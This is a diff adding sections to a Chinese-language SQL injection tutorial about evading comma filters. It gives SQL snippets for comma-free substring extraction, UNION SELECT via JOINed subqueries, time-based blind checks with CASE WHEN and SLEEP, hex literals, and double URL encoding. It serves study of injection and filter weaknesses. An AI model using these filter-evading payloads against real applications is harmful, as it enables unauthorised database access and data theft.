@@ -807,34 +807,111 @@ SELECT username FROM users LIMIT 1 OFFSET 2;
 
 
 
+#### 2. 字符串截取与定位绕过：`FROM ... FOR ...`、`POSITION`、`LIKE`
+
+布尔盲注和时间盲注的核心是逐字符判断数据，常用 `SUBSTR`、`SUBSTRING`、`MID`、`LEFT` 等函数。这些函数都有无需逗号的等价形式。
+
+例：
+```
+-- 1) FROM ... FOR ... 语法替代（MySQL 中 SUBSTR/SUBSTRING/MID 均支持）
+SELECT SUBSTR(database() FROM 1 FOR 1);
+SELECT SUBSTRING(database() FROM 1 FOR 1);
+SELECT MID(database() FROM 1 FOR 1);
+
+-- 2) 截取末尾 n 个字符（替代 RIGHT(str, 2)，MySQL 支持负偏移）
+SELECT SUBSTR('abcdef' FROM -2);  -- 返回 'ef'
+
+-- 3) 定位子串（替代需要逗号的 INSTR / LOCATE）
+SELECT POSITION('a' IN database());
+
+-- 4) 直接绕开截取函数：使用 LIKE 或 REGEXP / RLIKE
+SELECT database() LIKE 's%';
+SELECT database() LIKE BINARY 'S%';  -- MySQL 中区分大小写
+SELECT database() REGEXP '^s';
+```
+
+
+- **数据库差异**：`SUBSTRING(str FROM pos FOR len)` 和 `POSITION(sub IN str)` 属于 ANSI SQL 语法，PostgreSQL 也支持；SQL Server 的 `SUBSTRING()` 不支持 `FROM ... FOR ...`，但可以用 `LIKE` 模式匹配（例如 `LIKE 's%'`）规避。
 
 
 
 
 
+#### 3. `UNION SELECT` 多列拼接绕过：`JOIN`
+
+联合查询需要保证前后 `SELECT` 的列数一致。当逗号被过滤时，无法直接写 `UNION SELECT 1, 2, 3`，此时可以通过**派生表（子查询）水平拼接**的方式构造多列结果：
+
+例：
+```
+-- 含逗号：构造 3 列
+SELECT id, username, email FROM users WHERE id = -1
+UNION SELECT 1, 2, 3;
+
+-- 绕过写法：每张子查询表输出 1 列，通过 JOIN 横向合并为 3 列
+SELECT id, username, email FROM users WHERE id = -1
+UNION SELECT * FROM (SELECT 1) AS a
+  JOIN (SELECT 2) AS b
+  JOIN (SELECT 3) AS c;
+```
+
+
+
+- **原理与约束**：每个 `(SELECT ...)` 生成一张 1 行 1 列的临时表，经过 `JOIN` 笛卡尔积拼接后成为 1 行 3 列的结果集，整个过程完全没有逗号。
+    
+- **语法细节**：
+    
+    - MySQL 要求 `FROM` 子句中的每个派生表必须拥有**独立的别名**（如上面的 `a`、`b`、`c`）。
+        
+    - 在 PostgreSQL 等语法更严格的数据库中，`JOIN` 必须带 `ON` 条件或改用 `CROSS JOIN`，因此写成 `CROSS JOIN` 的通用性更强（在 MySQL 和 PostgreSQL 中均有效）。
+        
+    - 如果需要同时提取多条记录，还可以结合 `GROUP_CONCAT(table_name)`（默认单参数无逗号）或 `GROUP_CONCAT(table_name SEPARATOR '|')` 放入其中一个子查询中。
+
+
+
+#### 4. 条件判断绕过：`CASE WHEN`
+
+时间盲注或布尔盲注常使用 `IF(condition, true_expr, false_expr)`，里面包含两个逗号。标准 SQL 提供的 `CASE WHEN` 结构可以完全替代它：
+
+例：
+```
+-- 含逗号：IF 函数（MySQL）
+SELECT IF(1=1, SLEEP(3), 0);
+
+-- 绕过写法：CASE WHEN 表达式（几乎所有主流数据库均通用）
+SELECT CASE WHEN (1=1) THEN SLEEP(3) ELSE 0 END;
+```
 
 
 
 
+#### 5. 字符构造、区间比较与多值枚举绕过
+
+除了核心结构外，构造常量或做范围筛选时也有常见替代：
+
+例：
+```
+-- 1) 十六进制替代 CHAR(97, 98, 99)（MySQL 常见，同时可绕过引号过滤）
+SELECT 0x616263;  -- 等价于 'abc'
+
+-- 2) BETWEEN ... AND ... 替代 GREATEST/LEAST 或多条件范围判断
+SELECT ASCII(SUBSTR(database() FROM 1 FOR 1)) BETWEEN 97 AND 122;
+
+-- 3) 逻辑 OR 替代 IN (1, 2, 3)
+SELECT * FROM users WHERE id = 1 OR id = 2 OR id = 3;
+```
+
+- **关于 `||` 字符串拼接的常见误区**：在 PostgreSQL、SQLite 和 Oracle 中，可以用 `'a' || 'b'` 替代 `CONCAT('a', 'b')` 来消除逗号；但在 **MySQL 默认配置下**，`||` 表示逻辑 `OR` 而非字符串拼接（除非显式开启了 `PIPES_AS_CONCAT` SQL 模式），这一点在学习测试和审计时很容易混淆。
 
 
 
 
+#### 6. 传输与解析层差异绕过（补充）
 
+除了纯 SQL 语法替换，如果防护逻辑与后端应用存在**解析不一致**，还会出现编码层面的绕过：
 
-
-
-
-
-
-
-
-
-
-
-
-
-
+- **URL 编码 / 双重编码**：将 `,` 编码为 `%2c` 或 `%252c`，当过滤器只检查原始请求串而后端框架多做了一次解码时，过滤就会失效。
+    
+- **宽字节 / Unicode 归一化差异**：极少数涉及前端/网关与后端字符集或归一化规则不一致的场景，可能在清洗后还原出 `,`。
 
 
 
